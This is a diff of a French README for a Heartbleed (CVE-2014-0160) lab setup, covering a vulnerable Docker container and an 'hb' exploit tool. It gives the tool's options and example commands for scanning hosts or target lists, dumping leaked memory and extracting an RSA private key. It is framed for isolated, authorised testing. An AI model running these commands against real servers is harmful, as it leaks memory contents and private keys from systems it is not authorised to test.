@@ -1,56 +1,79 @@
 # README — heartbleed-box & hb (Defribulator v1.20)
 
+
 > **Cadre d’utilisation :** utilisez cet environnement et l’outil `hb` uniquement sur des systèmes isolés, des laboratoires de test ou des cibles pour lesquelles vous disposez d’une autorisation explicite.
+
 
 `hb` permet de tester et d’exploiter **CVE-2014-0160 (Heartbleed)** afin d’inspecter la mémoire retournée par un service TLS vulnérable et, éventuellement, d’extraire une clé privée RSA.
 
+
 Heartbleed est une vulnérabilité de lecture hors limites (*buffer over-read*) affectant les implémentations TLS et DTLS d’OpenSSL 1.0.1 antérieures à 1.0.1g. Elle peut permettre à un attaquant distant d’obtenir des informations sensibles présentes dans la mémoire du processus, notamment des clés privées. [NVD — CVE-2014-0160](https://nvd.nist.gov/vuln/detail/CVE-2014-0160)
 
-## 1. Charger et démarrer l’archive Docker
 
-### Charger l’image locale
+## 1. Construire et démarrer l’image Docker (LE SERVEUR)
+
+
+### Construire l’image locale
+
+
+Depuis le répertoire contenant le `Dockerfile` :
+
 
 ```bash
-docker load -i heartbleed-box.tar
+docker build -t heartbleed-box:latest .
 ```
 
-### Vérifier le nom et le tag de l’image chargée
+
+### Vérifier le nom et le tag de l’image construite
+
 
 ```bash
 docker images
 ```
 
+
 ### Démarrer le conteneur
+
 
 ```bash
 ./run.sh
 ```
 
+
 ### Vérifier que le conteneur tourne et consulter les logs
+
 
 ```bash
 docker ps -a
 docker logs -f heartbleed-box
 ```
 
+
 ### Arrêter et nettoyer le conteneur (optionnel)
+
 
 ```bash
 docker stop heartbleed-box
 docker rm heartbleed-box
 ```
 
+
 ## 2. Utilisation de `hb`
+
 
 `hb` est un exécutable issu de PyInstaller permettant de tester et d’exploiter CVE-2014-0160 afin d’inspecter la mémoire retournée et de tenter d’extraire une clé privée RSA.
 
+
 ### Syntaxe générale
+
 
 ```bash
 ./hb <serveur> [options]
 ```
 
+
 ### Options disponibles
+
 
 | Option | Description |
 |---|---|
@@ -67,64 +90,79 @@ docker rm heartbleed-box
 | `-d`, `--donotdisplay` | Masque l’affichage des données à l’écran, pratique lors de l’extraction d’une clé. |
 | `-e`, `--extractkey` | Tente d’extraire la clé privée RSA. Nécessite `openssl` et `pyasn1`. |
 
+
 ## 3. Exemples de commandes `hb`
+
 
 ### Test simple sur le conteneur local
 
+
 Le port mappé est `4433` :
+
 
 ```bash
 ./hb ip_du_serveur -p 4433 -v
 ```
 
+
 ### Scan avec plusieurs connexions et ajustement de la longueur mémoire
+
 
 ```bash
 ./hb ip_du_serveur -p 4433 -l 0x4000 -n 20 -v
 ```
 
+
 ### Scan d’une liste de cibles depuis un fichier
 
+
 Créez un fichier `targets.txt`, par exemple :
+
 
 ```text
 192.168.1.10:4433
 ```
 
+
 Puis lancez :
+
 
 ```bash
 ./hb -f targets.txt -n 10 -v
 ```
 
+
 ### Test sur un service nécessitant STARTTLS
 
+
 Exemple avec SMTP :
+
 
 ```bash
 ./hb mail.exemple.local -p 25 -s -v
 ```
 
+
 ### Sauvegarde des données brutes, ASCII et hexdump
+
 
 ```bash
 ./hb ip_du_serveur -p 4433 -n 50 -x -r dump_brut.bin -a dump_ascii.txt
 ```
 
+
 ### Extraction de clé privée RSA sans encombrer le terminal
+
 
 ```bash
 ./hb ip_du_serveur -p 4433 -n 200 -d -e -r mem_capture.bin
 ```
 
 
-### Pour stopper
 
-```bash
-docker stop heartbleed-box
-```
 
-## 5. Références
+## Références
+
 
 - [NVD — CVE-2014-0160](https://nvd.nist.gov/vuln/detail/CVE-2014-0160)
 - [CERT-FR — CERTFR-2014-AVI-156](https://www.cert.cyber.gouv.fr/avis/CERTFR-2014-AVI-156)
